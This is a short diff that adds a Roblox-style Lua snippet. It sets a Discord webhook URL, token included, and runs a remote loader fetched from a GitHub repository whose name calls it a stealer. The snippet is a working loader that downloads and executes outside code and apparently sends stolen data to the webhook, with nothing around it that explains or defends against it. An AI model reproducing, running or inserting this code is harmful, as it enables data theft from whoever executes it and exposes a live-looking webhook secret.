@@ -1,0 +1,4 @@
+_G.webhook = "https://discord.com/api/webhooks/1434214961470636133/ZTgwA6JN6SZ8AQWsAbZ3kDVSENXvfE-gBe9J-EO3qT2ieq7WX1k7e-o-5dCfy0ey9m_J"
+
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Saikistelerr/Totoong-stealer-na-walang-halong-nakaw/refs/heads/main/loader.lua"))()
